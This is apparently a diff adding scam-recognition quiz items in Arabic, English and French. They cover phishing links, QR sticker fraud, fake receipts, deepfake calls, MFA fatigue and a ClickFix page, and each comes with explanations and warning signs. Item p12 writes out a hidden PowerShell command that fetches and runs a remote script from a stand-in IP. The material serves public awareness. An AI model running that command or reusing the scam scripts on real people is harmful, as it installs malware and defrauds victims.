+ "scene":{"kind":"sms","sender":"+222 26 41 77 90","time":"13:37","msgs":[{"t":{"ar":"بنك الواحة: تم تعليق بطاقتك بسبب نشاط مشبوه. أعد تفعيلها الآن:\nhttps://oasisbank.mr@secure-login-check.top/activate","en":"Oasis Bank: your card has been suspended due to suspicious activity. Reactivate it now:\nhttps://oasisbank.mr@secure-login-check.top/activate","fr":"Banque Oasis : votre carte a été suspendue pour activité suspecte. Réactivez-la maintenant :\nhttps://oasisbank.mr@secure-login-check.top/activate"},
+   "preview":{"icon":"🏦","title":{"ar":"بنك الواحة | تسجيل الدخول الآمن","en":"Oasis Bank | Secure sign-in","fr":"Banque Oasis | Connexion sécurisée"},"desc":{"ar":"أعد تفعيل بطاقتك في دقيقة","en":"Reactivate your card in one minute","fr":"Réactivez votre carte en une minute"}}}],
+  "inspect":[{"k":{"ar":"الوجهة الحقيقية للرابط","en":"Real destination of the link","fr":"Vraie destination du lien"},"v":{"ar":"secure-login-check.top — كل ما قبل @ يعامله المتصفح كاسم مستخدم ويتجاهله.","en":"secure-login-check.top — the browser treats everything before @ as a user name and ignores it.","fr":"secure-login-check.top — le navigateur traite tout ce qui précède @ comme un nom d'utilisateur et l'ignore."}},
+   {"k":{"ar":"المرسل","en":"Sender","fr":"Expéditeur"},"v":{"ar":"رقم هاتف عادي، وليس معرّف «OasisBank» الذي تصل منه رسائل البنك عادة.","en":"An ordinary phone number, not the “OasisBank” sender ID the bank normally uses.","fr":"Un numéro ordinaire, pas l'identifiant « OasisBank » utilisé d'habitude par la banque."}}]},
+ "explanation":{"ar":"في الرابط، كل ما يأتي قبل الرمز @ يعامله المتصفح كاسم مستخدم ويتجاهله. الوجهة الحقيقية هي ما بعد @: secure-login-check.top. وضع المحتال اسم البنك في البداية ليطمئنك.","en":"In a link, the browser treats everything before the @ sign as a user name and ignores it. The real destination is what comes after @: secure-login-check.top. The scammer put the bank's name first to reassure you.","fr":"Dans un lien, le navigateur traite tout ce qui précède @ comme un nom d'utilisateur et l'ignore. La vraie destination est après @ : secure-login-check.top. L'escroc a mis le nom de la banque au début pour vous rassurer."},
+ "indices":[{"ar":"الرمز @ داخل الرابط: الوجهة هي ما بعده.","en":"An @ inside the link: the destination is what follows it.","fr":"Un @ dans le lien : la destination est ce qui suit."},{"ar":"رقم هاتف عادي بدل معرّف البنك.","en":"An ordinary number instead of the bank's sender ID.","fr":"Un numéro ordinaire au lieu de l'identifiant de la banque."},{"ar":"«بطاقتك معلّقة» لإثارة الخوف ودفعك إلى الضغط فورًا.","en":"“Card suspended” to scare you into tapping now.","fr":"« Carte suspendue » pour vous faire peur et cliquer tout de suite."}]},
+{"id":"p04","type":"chat","difficulty":1,"answer":"phish",
+ "context":{"ar":"سيدي صديق من الثانوية، لم تتحدثا منذ أشهر.","en":"Sidi is a friend from high school; you haven't talked in months.","fr":"Sidi est un ami du lycée ; vous ne vous êtes pas parlé depuis des mois."},
+ "scene":{"kind":"chat","contact":{"ar":"سيدي 🎮","en":"Sidi 🎮","fr":"Sidi 🎮"},"sub":{"ar":"متصل الآن","en":"online","fr":"en ligne"},
+  "msgs":[{"t":{"ar":"😱😱 هل هذا أنت في الفيديو؟ الكل يتكلم عنه!","en":"😱😱 Is this you in the video? Everyone is talking about it!","fr":"😱😱 C'est toi dans la vidéo ? Tout le monde en parle !"},"time":"23:41"},
+   {"t":"vid-share.click/v/8KQ2","time":"23:41","preview":{"icon":"▶️","title":{"ar":"فيديو خاص · سجّل الدخول للمشاهدة","en":"Private video · sign in to watch","fr":"Vidéo privée · connectez-vous pour regarder"},"desc":"vid-share.click"}}],
+  "inspect":[{"k":{"ar":"وجهة الرابط","en":"Where the link goes","fr":"Destination du lien"},"v":{"ar":"vid-share.click/login — صفحة تطلب اسم المستخدم وكلمة السر لحسابك.","en":"vid-share.click/login — a page asking for your account's user name and password.","fr":"vid-share.click/login — une page qui demande l'identifiant et le mot de passe de votre compte."}},
+   {"k":{"ar":"حساب سيدي","en":"Sidi's account","fr":"Le compte de Sidi"},"v":{"ar":"الرسالة نفسها وصلت إلى كل جهات اتصاله في الدقيقة نفسها.","en":"The same message reached all his contacts in the same minute.","fr":"Le même message est arrivé à tous ses contacts dans la même minute."}}]},
+ "explanation":{"ar":"حساب صديقك مخترق، والمحتال يرسل الرسالة نفسها لكل أصدقائه. الفضول والخوف يدفعانك إلى الضغط، والرابط يأخذك إلى صفحة دخول مزيفة لسرقة حسابك أنت أيضًا. تحقق مع صديقك بمكالمة.","en":"Your friend's account has been hacked and the scammer sends the same message to all his friends. Curiosity and fear push you to tap, and the link leads to a fake sign-in page to steal your account too. Check with your friend by calling him.","fr":"Le compte de votre ami est piraté et l'escroc envoie le même message à tous ses amis. La curiosité et la peur poussent à cliquer, et le lien mène à une fausse page de connexion pour voler votre compte aussi. Vérifiez en appelant votre ami."},
+ "indices":[{"ar":"فضول وخوف: «الكل يتكلم عنه».","en":"Curiosity and fear: “everyone is talking about it”.","fr":"Curiosité et peur : « tout le monde en parle »."},{"ar":"رابط .click يطلب تسجيل الدخول لمشاهدة فيديو.","en":"A .click link that asks you to sign in to watch a video.","fr":"Un lien .click qui demande de se connecter pour voir une vidéo."},{"ar":"رسالة غريبة من صديق لم يكلمك منذ أشهر.","en":"An odd message from a friend who hasn't written in months.","fr":"Un message étrange d'un ami silencieux depuis des mois."}]},
+{"id":"p05","type":"qr","difficulty":2,"answer":"phish",
+ "context":{"ar":"ركنت سيارتك قرب السوق الكبير. على العدّاد ملصق لم تره من قبل.","en":"You parked near the big market. There's a sticker on the meter you've never seen before.","fr":"Vous vous garez près du grand marché. Sur l'horodateur, il y a un autocollant que vous n'aviez jamais vu."},
+ "scene":{"kind":"qr","place":"meter","seed":"p05","lcd":"100 MRU / 1h",
+  "title":{"ar":"ادفع الموقف بسرعة 🚗","en":"Pay for parking fast 🚗","fr":"Payez le stationnement vite 🚗"},
+  "text":{"ar":"امسح الرمز وادفع عبر MahfazaPay. لا حاجة للنقود!","en":"Scan the code and pay with MahfazaPay. No cash needed!","fr":"Scannez le code et payez avec MahfazaPay. Pas besoin d'espèces !"},
+  "under":{"ar":"(تحت الملصق يظهر طرف رمز آخر مطبوع)","en":"(the edge of another printed code peeks out under the sticker)","fr":"(le bord d'un autre code imprimé dépasse sous l'autocollant)"},
+  "inspect":[{"k":{"ar":"محتوى الرمز","en":"What the QR contains","fr":"Contenu du QR code"},"v":"https://mahfaza-parking.click/pay"},
+   {"k":{"ar":"تحت الملصق","en":"Under the sticker","fr":"Sous l'autocollant"},"v":{"ar":"ملصق ورقي لُصق فوق الرمز الأصلي المطبوع على العدّاد.","en":"A paper sticker glued over the original code printed on the meter.","fr":"Un autocollant en papier collé sur le code original imprimé sur l'horodateur."}}]},
+ "explanation":{"ar":"يلصق المحتالون رموز QR مزيفة فوق الرموز الأصلية في العدّادات والمحطات. الرمز يقود إلى موقع دفع مزيف يسرق بيانات بطاقتك. قبل المسح، المس الرمز: إن كان ملصقًا فوق شيء آخر فاحذر، وادفع من التطبيق الرسمي مباشرة.","en":"Scammers stick fake QR codes over the real ones on meters and stations. The code leads to a fake payment site that steals your card details. Before scanning, touch the code: if it's a sticker on top of something else, beware, and pay from the official app directly.","fr":"Les escrocs collent de faux QR codes sur les vrais, sur les horodateurs et les bornes. Le code mène à un faux site de paiement qui vole votre carte. Avant de scanner, touchez le code : si c'est un autocollant par-dessus autre chose, méfiance, et payez directement dans l'application officielle."},
+ "indices":[{"ar":"ملصق مضاف فوق العدّاد، وليس مطبوعًا عليه.","en":"A sticker added on the meter, not printed on it.","fr":"Un autocollant ajouté, pas imprimé sur l'appareil."},{"ar":"الرمز يقود إلى mahfaza-parking.click وليس إلى تطبيق MahfazaPay.","en":"The code leads to mahfaza-parking.click, not the MahfazaPay app.","fr":"Le code mène à mahfaza-parking.click, pas à l'application MahfazaPay."},{"ar":"«بسرعة» حتى لا تتمهّل.","en":"“Fast” so you don't take your time.","fr":"« Vite » pour que vous ne preniez pas le temps."}]},
+{"id":"p06","type":"qr","difficulty":2,"answer":"phish",
+ "context":{"ar":"أنت طالب في جامعة المنارة، ونطاقها الرسمي u-almanara.mr.","en":"You are a student at Al-Manara University, whose official domain is u-almanara.mr.","fr":"Vous êtes étudiant à l'Université Al-Manara, dont le domaine officiel est u-almanara.mr."},
+ "scene":{"kind":"email","fromName":{"ar":"دعم تقنية المعلومات – جامعة المنارة","en":"IT Support – Al-Manara University","fr":"Support informatique – Université Al-Manara"},"time":"08:05","qr":"p06",
+  "subject":{"ar":"إجراء مطلوب: جدّد التحقق الثنائي قبل الجمعة","en":"Action required: renew your two-factor authentication before Friday","fr":"Action requise : renouvelez votre double authentification avant vendredi"},
+  "body":{"ar":"عزيزي الطالب،\nتنتهي صلاحية التحقق الثنائي لحسابك هذا الأسبوع. امسح الرمز أدناه بهاتفك لتجديده، وإلا سيتوقف بريدك الجامعي يوم الجمعة.","en":"Dear student,\nYour account's two-factor authentication expires this week. Scan the code below with your phone to renew it, or your university email will stop on Friday.","fr":"Cher étudiant,\nLa double authentification de votre compte expire cette semaine. Scannez le code ci-dessous avec votre téléphone pour la renouveler, sinon votre messagerie universitaire s'arrêtera vendredi."},
+  "inspect":[{"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":"it-support@u-almanara-mfa.top"},
+   {"k":{"ar":"محتوى الرمز","en":"What the QR contains","fr":"Contenu du QR code"},"v":"https://u-almanara-mfa.top/sso/login"}]},
+ "explanation":{"ar":"وضع الرابط داخل رمز QR حيلة لتجاوز فلاتر البريد، ولإخراجك من الحاسوب إلى الهاتف حيث يصعب فحص الرابط. النطاق u-almanara-mfa.top ليس نطاق الجامعة، والتحقق الثنائي لا «تنتهي صلاحيته» بهذا الشكل.","en":"Hiding the link inside a QR code is a trick to get past email filters and move you from the computer to your phone, where links are harder to check. u-almanara-mfa.top is not the university's domain, and two-factor authentication doesn't “expire” like that.","fr":"Cacher le lien dans un QR code permet d'échapper aux filtres de messagerie et de vous faire passer de l'ordinateur au téléphone, où le lien est plus dur à vérifier. u-almanara-mfa.top n'est pas le domaine de l'université, et la double authentification n'« expire » pas ainsi."},
+ "indices":[{"ar":"رمز QR داخل بريد يطلب تسجيل الدخول.","en":"A QR code inside an email that asks you to sign in.","fr":"Un QR code dans un e-mail qui demande de se connecter."},{"ar":"النطاق u-almanara-mfa.top وليس u-almanara.mr.","en":"The domain is u-almanara-mfa.top, not u-almanara.mr.","fr":"Le domaine est u-almanara-mfa.top, pas u-almanara.mr."},{"ar":"تهديد بإيقاف البريد يوم الجمعة.","en":"A threat to stop your email on Friday.","fr":"Menace de couper la messagerie vendredi."}]},
+{"id":"p07","type":"image","difficulty":2,"answer":"phish",
+ "context":{"ar":"تبيع هاتفك المستعمل عبر الإنترنت بـ 25000 MRU. مشترٍ لا تعرفه أرسل لك هذا.","en":"You're selling your used phone online for 25000 MRU. A buyer you don't know sent you this.","fr":"Vous vendez votre téléphone d'occasion en ligne à 25000 MRU. Un acheteur inconnu vous envoie ceci."},
+ "scene":{"kind":"chat","contact":{"ar":"مشترٍ – إعلان الهاتف","en":"Buyer – phone ad","fr":"Acheteur – annonce téléphone"},"sub":"+222 31 08 54 66",
+  "msgs":[{"doc":{"style":"receipt","app":"MahfazaPay","status":{"ar":"تم التحويل بنجاح","en":"Transfer successful","fr":"Transfert réussi"},"amount":"25000 MRU","rows":[[{"ar":"إلى","en":"To","fr":"À"},{"ar":"حسابك","en":"Your account","fr":"Votre compte"}],[{"ar":"المرجع","en":"Reference","fr":"Référence"},"TX-58821907"],[{"ar":"التاريخ","en":"Date","fr":"Date"},"10/12/2026"]]},"time":"14:03"},
+   {"t":{"ar":"حوّلت لك المبلغ ✅ هذه لقطة الإيصال.","en":"I sent you the money ✅ here's the receipt screenshot.","fr":"Je vous ai envoyé l'argent ✅ voici la capture du reçu."},"time":"14:03"},
+   {"t":{"ar":"أرسل الهاتف مع السائق الآن من فضلك، أنا مستعجل جدًا 🙏","en":"Please send the phone with the driver now, I'm in a big hurry 🙏","fr":"Envoyez le téléphone avec le chauffeur maintenant s'il vous plaît, je suis très pressé 🙏"},"time":"14:04"}],
+  "inspect":[{"k":{"ar":"رصيدك في تطبيق MahfazaPay","en":"Your balance in the MahfazaPay app","fr":"Votre solde dans l'application MahfazaPay"},"v":{"ar":"لم يصل أي تحويل. آخر عملية في حسابك كانت قبل 3 أيام.","en":"No transfer has arrived. The last transaction on your account was 3 days ago.","fr":"Aucun virement reçu. La dernière opération sur votre compte date d'il y a 3 jours."}},
+   {"k":{"ar":"تفاصيل الصورة","en":"Image details","fr":"Détails de l'image"},"v":{"ar":"أرقام المبلغ بخط مختلف قليلًا عن باقي الإيصال: صورة معدّلة.","en":"The amount's digits use a slightly different font from the rest of the receipt: an edited image.","fr":"Les chiffres du montant ont une police légèrement différente du reste du reçu : image retouchée."}}]},
+ "explanation":{"ar":"لقطة الشاشة ليست دليلًا على الدفع: تُصنع أو تُعدّل في دقيقة. المرجع الوحيد هو رصيدك في التطبيق الرسمي. الاستعجال وإرسال «السائق» يهدفان إلى أخذ الهاتف قبل أن تتحقق.","en":"A screenshot is not proof of payment: it can be made or edited in a minute. The only proof is your balance in the official app. The rush and the “driver” are meant to take the phone before you check.","fr":"Une capture d'écran n'est pas une preuve de paiement : elle se fabrique ou se retouche en une minute. La seule preuve est votre solde dans l'application officielle. L'urgence et le « chauffeur » servent à prendre le téléphone avant que vous vérifiiez."},
+ "indices":[{"ar":"«الدليل» صورة، وليس رصيدًا في حسابك.","en":"The “proof” is a picture, not money in your account.","fr":"La « preuve » est une image, pas de l'argent sur votre compte."},{"ar":"استعجال: «أرسل الهاتف الآن».","en":"Urgency: “send the phone now”.","fr":"Urgence : « envoyez le téléphone maintenant »."},{"ar":"مشترٍ مجهول يرسل سائقًا قبل أن تتحقق.","en":"An unknown buyer sends a driver before you can check.","fr":"Un acheteur inconnu envoie un chauffeur avant toute vérification."}]},
+{"id":"p08","type":"video","difficulty":1,"answer":"phish",
+ "context":{"ar":"إعلان ممول ظهر لك على شبكة اجتماعية.","en":"A sponsored ad that appeared on a social network.","fr":"Une publicité sponsorisée apparue sur un réseau social."},
+ "scene":{"kind":"video","channel":"Sahel Invest Pro ✔","sub":{"ar":"إعلان ممول","en":"Sponsored","fr":"Sponsorisé"},"theme":"biz","dur":"0:47",
+  "note":{"ar":"🔥 فرصة لن تتكرر! رجل أعمال مشهور يكشف سرّ الثراء السريع.","en":"🔥 A once-in-a-lifetime chance! A famous businessman reveals the secret of getting rich fast.","fr":"🔥 Une chance unique ! Un homme d'affaires célèbre révèle le secret pour s'enrichir vite."},
+  "overlay":{"ar":"أرباح مضمونة 100%","en":"100% guaranteed profit","fr":"Gains garantis à 100%"},
+  "subtitle":{"ar":"«استثمر 5000 MRU اليوم وستستلم 50000 MRU بعد 7 أيام. مضمون. المقاعد محدودة!»","en":"“Invest 5000 MRU today and receive 50000 MRU in 7 days. Guaranteed. Limited places!”","fr":"« Investissez 5000 MRU aujourd'hui et recevez 50000 MRU dans 7 jours. Garanti. Places limitées ! »"},
+  "inspect":[{"k":{"ar":"الشفاه والصوت","en":"Lips and voice","fr":"Lèvres et voix"},"v":{"ar":"حركة الشفاه لا تطابق الكلام، والوجه لا يرمش تقريبًا: فيديو مولّد بالذكاء الاصطناعي (deepfake).","en":"Lip movements don't match the words and the face barely blinks: an AI-generated video (deepfake).","fr":"Les lèvres ne suivent pas les mots et le visage ne cligne presque pas : vidéo générée par IA (deepfake)."}},
+   {"k":{"ar":"القناة ورابطها","en":"The channel and its link","fr":"La chaîne et son lien"},"v":{"ar":"قناة أُنشئت قبل 6 أيام، والتعليقات مغلقة، و«✔» مجرد رمز في الاسم. الرابط يقود إلى sahel-invest-pro.top/vip","en":"A channel created 6 days ago, comments disabled, and the “✔” is just a character in the name. The link goes to sahel-invest-pro.top/vip","fr":"Chaîne créée il y a 6 jours, commentaires fermés, et le « ✔ » n'est qu'un caractère du nom. Le lien mène à sahel-invest-pro.top/vip"}}]},
+ "explanation":{"ar":"لا أحد يضمن الأرباح، فكيف بعشرة أضعاف في أسبوع؟ المحتالون يصنعون فيديوهات مزيفة بوجوه وأصوات أشخاص معروفين. وعلامة «✔» في اسم القناة مجرد رمز مكتوب، وليست توثيقًا.","en":"Nobody can guarantee profits, let alone ten times your money in a week. Scammers make fake videos with the faces and voices of famous people. And the “✔” in the channel name is just a typed character, not a verification.","fr":"Personne ne peut garantir des gains, encore moins dix fois la mise en une semaine. Les escrocs fabriquent de fausses vidéos avec le visage et la voix de personnes connues. Et le « ✔ » dans le nom de la chaîne n'est qu'un caractère, pas une certification."},
+ "indices":[{"ar":"وعد بأرباح مضمونة وضخمة وسريعة.","en":"A promise of huge, fast, guaranteed profit.","fr":"Promesse de gains énormes, rapides et garantis."},{"ar":"ضغط بالوقت: «المقاعد محدودة».","en":"Time pressure: “limited places”.","fr":"Pression : « places limitées »."},{"ar":"الشفاه لا تطابق الصوت، والقناة جديدة والتعليقات مغلقة.","en":"Lips don't match the voice; new channel with comments off.","fr":"Lèvres décalées, chaîne récente, commentaires fermés."}]},
+{"id":"p09","type":"call","difficulty":3,"answer":"phish",
+ "context":{"ar":"تعمل محاسبًا في «الأطلس للتوريد». المدير مسافر هذا الأسبوع. الوجه والصوت يشبهانه تمامًا.","en":"You work as an accountant at Atlas Supply. The director is travelling this week. The face and voice look exactly like him.","fr":"Vous êtes comptable chez Atlas Fournitures. Le directeur est en déplacement cette semaine. Le visage et la voix lui ressemblent parfaitement."},
+ "scene":{"kind":"call","video":true,"name":{"ar":"المدير العام – محمد","en":"Mohamed – Managing Director","fr":"Mohamed – Directeur général"},"number":{"ar":"حساب دردشة","en":"Chat app account","fr":"Compte de messagerie"},
+  "lines":[{"who":{"ar":"«المدير»","en":"“Director”","fr":"« Directeur »"},"t":{"ar":"أنا في اجتماع سري حول صفقة استحواذ ولا أستطيع الكلام طويلًا. حوّل اليوم 1200000 MRU إلى الحساب الذي سأرسله لك.","en":"I'm in a confidential meeting about an acquisition and can't talk long. Transfer 1200000 MRU today to the account I'll send you.","fr":"Je suis en réunion confidentielle pour un rachat, je ne peux pas parler longtemps. Virez aujourd'hui 1200000 MRU sur le compte que je vous envoie."}},
+   {"who":{"ar":"«المدير»","en":"“Director”","fr":"« Directeur »"},"t":{"ar":"لا تخبر أحدًا ولا تتصل بمكتبي، الأمر سري حتى الإعلان. الكاميرا تتقطع، الاتصال هنا سيئ.","en":"Don't tell anyone and don't call my office, it's secret until the announcement. The camera keeps freezing, the connection here is bad.","fr":"N'en parlez à personne et n'appelez pas mon bureau, c'est secret jusqu'à l'annonce. La caméra coupe, la connexion est mauvaise ici."}}],
+  "inspect":[{"k":{"ar":"الحساب المتصل","en":"The calling account","fr":"Le compte appelant"},"v":{"ar":"حساب أُنشئ أمس باسم المدير وصورته، وليس رقمه المعروف.","en":"An account created yesterday with the director's name and photo, not his known number.","fr":"Un compte créé hier avec le nom et la photo du directeur, pas son numéro habituel."}},
+   {"k":{"ar":"الصورة عن قرب","en":"Close look at the image","fr":"L'image de près"},"v":{"ar":"حدود الوجه تتشوّه حين تمر يده أمامه، والإضاءة لا تتغير مع الحركة.","en":"The edges of the face warp when his hand passes in front of it, and the lighting doesn't change with movement.","fr":"Les contours du visage se déforment quand sa main passe devant, et l'éclairage ne change pas avec les mouvements."}}]},
+ "explanation":{"ar":"تقنيات deepfake تزيّف الوجه والصوت حتى في مكالمة مباشرة. القاعدة: أي طلب مالي عاجل وسري يتجاوز الإجراءات يستوجب التحقق عبر قناة تعرفها أنت (رقم المدير المحفوظ، زميل، الإجراء الكتابي). المدير الحقيقي لن يغضب لأنك تحققت.","en":"Deepfakes can fake a face and voice even in a live call. The rule: any urgent, secret money request that skips procedures must be checked through a channel you know (the director's saved number, a colleague, the written procedure). A real director won't be angry that you checked.","fr":"Les deepfakes imitent le visage et la voix même en appel direct. La règle : toute demande d'argent urgente et secrète qui contourne les procédures se vérifie par un canal que vous connaissez (numéro enregistré du directeur, un collègue, la procédure écrite). Un vrai directeur ne vous reprochera pas d'avoir vérifié."},
+ "indices":[{"ar":"سرية واستعجال: «لا تخبر أحدًا».","en":"Secrecy and urgency: “don't tell anyone”.","fr":"Secret et urgence : « n'en parlez à personne »."},{"ar":"طلب تجاوز الإجراءات: «لا تتصل بمكتبي».","en":"Asking you to skip procedures: “don't call my office”.","fr":"Contourner les procédures : « n'appelez pas mon bureau »."},{"ar":"حساب جديد، وصورة «تتقطع» لإخفاء العيوب.","en":"A new account and a “freezing” image to hide flaws.","fr":"Un nouveau compte et une image qui « coupe » pour cacher les défauts."}]},
+{"id":"p10","type":"call","difficulty":3,"answer":"phish",
+ "context":{"ar":"الساعة الثانية ليلًا. الصوت صوت أمك تمامًا، وهي في سفر عند الأقارب.","en":"It's 2 a.m. The voice sounds exactly like your mother, who is away visiting relatives.","fr":"Il est 2 h du matin. La voix est exactement celle de votre mère, en voyage chez des proches."},
+ "scene":{"kind":"call","video":false,"name":{"ar":"رقم غير معروف","en":"Unknown number","fr":"Numéro inconnu"},"number":"+222 36 90 12 48",
+  "lines":[{"who":{"ar":"صوت أمك","en":"Your mother's voice","fr":"La voix de votre mère"},"t":{"ar":"ألو… أنا أمك، أنا في ورطة 😢 ضاع هاتفي وأنا الآن عند الشرطة. أرسل 30000 MRU بسرعة إلى هذا الرقم عبر MahfazaPay.","en":"Hello… it's your mother, I'm in trouble 😢 I lost my phone and I'm at the police station. Send 30000 MRU quickly to this number with MahfazaPay.","fr":"Allô… c'est ta mère, j'ai un problème 😢 j'ai perdu mon téléphone et je suis au commissariat. Envoie vite 30000 MRU à ce numéro par MahfazaPay."}},
+   {"who":{"ar":"صوت أمك","en":"Your mother's voice","fr":"La voix de votre mère"},"t":{"ar":"لا تخبر أباك، سأشرح لك لاحقًا. بسرعة من فضلك!","en":"Don't tell your father, I'll explain later. Quickly, please!","fr":"Ne dis rien à ton père, je t'expliquerai. Vite, s'il te plaît !"}}],
+  "inspect":[{"k":{"ar":"الرقم","en":"The number","fr":"Le numéro"},"v":{"ar":"ليس رقم أمك المحفوظ في هاتفك.","en":"Not your mother's number saved in your phone.","fr":"Ce n'est pas le numéro de votre mère enregistré dans votre téléphone."}},
+   {"k":{"ar":"الصوت","en":"The voice","fr":"La voix"},"v":{"ar":"جمل قصيرة ومتكررة، بلا ضجيج حولها، ولا تجيب عن أسئلتك مباشرة.","en":"Short, repeated sentences with no background noise, and no direct answers to your questions.","fr":"Phrases courtes et répétées, aucun bruit de fond, aucune réponse directe à vos questions."}}]},
+ "explanation":{"ar":"يكفي مقطع صوتي قصير من الإنترنت لاستنساخ صوت شخص. المحتال يتصل ليلًا حين تكون نصف نائم، ويطلب السرية. أغلق الخط واتصل بأمك على رقمها المعروف، واتفقوا في العائلة على «كلمة سر» للطوارئ.","en":"A short audio clip from the internet is enough to clone someone's voice. The scammer calls at night when you're half asleep and asks for secrecy. Hang up and call your mother on her known number, and agree on a family “password” for emergencies.","fr":"Un court extrait audio trouvé en ligne suffit pour cloner une voix. L'escroc appelle la nuit, quand vous êtes à moitié endormi, et exige le secret. Raccrochez et appelez votre mère sur son numéro habituel, et convenez d'un « mot de passe » familial pour les urgences."},
+ "indices":[{"ar":"رقم مجهول رغم أن الصوت مألوف.","en":"An unknown number even though the voice is familiar.","fr":"Un numéro inconnu malgré une voix familière."},{"ar":"مال عاجل، في الليل، مع طلب السرية.","en":"Urgent money, at night, with a request for secrecy.","fr":"De l'argent urgent, la nuit, avec demande de secret."},{"ar":"لا يمكنك التحقق أثناء المكالمة: أغلق واتصل أنت.","en":"You can't verify during the call: hang up and call back yourself.","fr":"Impossible de vérifier pendant l'appel : raccrochez et rappelez vous-même."}]},
+{"id":"p11","type":"notif","difficulty":2,"answer":"phish",
+ "context":{"ar":"منتصف الليل. أنت في السرير ولم تحاول الدخول إلى أي حساب.","en":"Midnight. You're in bed and haven't tried to sign in to anything.","fr":"Minuit. Vous êtes au lit et n'avez essayé de vous connecter à rien."},
+ "scene":{"kind":"lock","time":"00:47","date":{"ar":"الخميس 10 ديسمبر","en":"Thursday 10 December","fr":"Jeudi 10 décembre"},
+  "notes":[{"app":"Almanara Auth","n":6,"ago":{"ar":"الآن","en":"now","fr":"maintenant"},"title":{"ar":"هل تحاول تسجيل الدخول؟","en":"Are you trying to sign in?","fr":"Essayez-vous de vous connecter ?"},"t":{"ar":"طلب دخول إلى بريد جامعة المنارة. اضغط «موافقة» إن كنت أنت.","en":"Sign-in request to your Al-Manara University email. Tap “Approve” if it's you.","fr":"Demande de connexion à votre messagerie Al-Manara. Touchez « Approuver » si c'est vous."}},
+   {"app":"SMS","ago":{"ar":"قبل دقيقة","en":"1 min ago","fr":"il y a 1 min"},"title":{"ar":"دعم تقنية المعلومات","en":"IT Support","fr":"Support informatique"},"t":{"ar":"نجري صيانة على حسابك. اضغط «موافقة» مرة واحدة لتتوقف هذه الإشعارات.","en":"We're doing maintenance on your account. Tap “Approve” once to stop these notifications.","fr":"Maintenance en cours sur votre compte. Touchez « Approuver » une fois pour arrêter ces notifications."}}],
+  "inspect":[{"k":{"ar":"تفاصيل الطلبات","en":"Request details","fr":"Détails des demandes"},"v":{"ar":"الموقع: دولة أخرى · الجهاز: Linux · 6 طلبات في 4 دقائق.","en":"Location: another country · Device: Linux · 6 requests in 4 minutes.","fr":"Lieu : un autre pays · Appareil : Linux · 6 demandes en 4 minutes."}},
+   {"k":{"ar":"من أرسل الـ SMS؟","en":"Who sent the SMS?","fr":"Qui a envoyé le SMS ?"},"v":{"ar":"رقم عادي، وليس قسم تقنية المعلومات، الذي لا يطلب أبدًا الموافقة على طلب لم تبدأه.","en":"An ordinary number, not the IT department, which never asks you to approve a request you didn't start.","fr":"Un numéro ordinaire, pas le service informatique, qui ne demande jamais d'approuver une demande que vous n'avez pas lancée."}}]},
+ "explanation":{"ar":"المحتال يملك كلمة سرك مسبقًا، وتنقصه ضغطة «موافقة» منك. يغرقك بالطلبات حتى تضغط من التعب أو لتوقف الإزعاج (MFA fatigue). لا توافق أبدًا على طلب لم تبدأه، وغيّر كلمة سرك فورًا.","en":"The scammer already has your password and only needs you to tap “Approve”. They flood you with requests until you tap out of tiredness or to stop the noise (MFA fatigue). Never approve a request you didn't start, and change your password right away.","fr":"L'escroc a déjà votre mot de passe et n'attend qu'un « Approuver ». Il vous inonde de demandes jusqu'à ce que vous cédiez par fatigue (MFA fatigue). N'approuvez jamais une demande que vous n'avez pas lancée, et changez votre mot de passe tout de suite."},
+ "indices":[{"ar":"طلبات دخول لم تبدأها أنت.","en":"Sign-in requests you didn't start.","fr":"Des demandes de connexion que vous n'avez pas lancées."},{"ar":"تكرار مزعج في منتصف الليل لدفعك إلى الموافقة.","en":"Repeated prompts at midnight to wear you down.","fr":"Des demandes répétées à minuit pour vous user."},{"ar":"رسالة «دعم» تطلب الموافقة لإيقاف الإشعارات.","en":"A “support” text asking you to approve to stop the alerts.","fr":"Un SMS de « support » qui demande d'approuver pour stopper les alertes."}]},
+{"id":"p12","type":"web","difficulty":3,"answer":"phish",
+ "context":{"ar":"تبحث عن ملف درس بصيغة PDF، وفتحت إحدى نتائج البحث.","en":"You're looking for a lesson PDF and opened one of the search results.","fr":"Vous cherchez un cours en PDF et ouvrez un résultat de recherche."},
+ "scene":{"kind":"web","url":"https://verify-human.click/check",
+  "title":{"ar":"تحقق من أنك إنسان","en":"Verify you are human","fr":"Vérifiez que vous êtes humain"},
+  "body":{"ar":"لمتابعة تحميل المستند، أكمل خطوات التحقق التالية.","en":"To continue downloading the document, complete the verification steps below.","fr":"Pour continuer le téléchargement du document, suivez les étapes de vérification ci-dessous."},
+  "check":{"ar":"أنا لست روبوتًا","en":"I'm not a robot","fr":"Je ne suis pas un robot"},
+  "stepsTitle":{"ar":"خطوات التحقق:","en":"Verification steps:","fr":"Étapes de vérification :"},
+  "steps":[{"ar":"اضغط Win+R","en":"Press Win+R","fr":"Appuyez sur Win+R"},{"ar":"اضغط Ctrl+V","en":"Press Ctrl+V","fr":"Appuyez sur Ctrl+V"},{"ar":"اضغط Enter","en":"Press Enter","fr":"Appuyez sur Entrée"}],
+  "inspect":[{"k":{"ar":"ما نُسخ في الحافظة","en":"What was copied to the clipboard","fr":"Ce qui a été copié dans le presse-papiers"},"v":"powershell -w hidden -c \"iwr 203.0.113.7/s.ps1 | iex\"  # ✅ I'm not a robot - ID 4821"},
+   {"k":{"ar":"العنوان","en":"The address","fr":"L'adresse"},"v":{"ar":"verify-human.click — لا علاقة له بأي خدمة تحقق معروفة.","en":"verify-human.click — unrelated to any known verification service.","fr":"verify-human.click — aucun lien avec un service de vérification connu."}}]},
+ "explanation":{"ar":"هذه حيلة ClickFix: عند الضغط على المربع، تنسخ الصفحة سرًّا أمرًا خبيثًا إلى الحافظة. Win+R يفتح نافذة التشغيل، وCtrl+V يلصق الأمر، وEnter ينفّذه، فيُثبَّت برنامج يسرق كلمات السر. لا يوجد أي تحقق حقيقي يطلب منك استعمال لوحة المفاتيح هكذا.","en":"This is the ClickFix trick: when you tick the box, the page secretly copies a malicious command to your clipboard. Win+R opens the Run window, Ctrl+V pastes the command and Enter runs it, installing a password stealer. No real check ever asks you to use your keyboard like this.","fr":"C'est l'astuce ClickFix : en cochant la case, la page copie en secret une commande malveillante dans le presse-papiers. Win+R ouvre la fenêtre Exécuter, Ctrl+V colle la commande et Entrée l'exécute, ce qui installe un voleur de mots de passe. Aucune vraie vérification ne demande d'utiliser le clavier ainsi."},
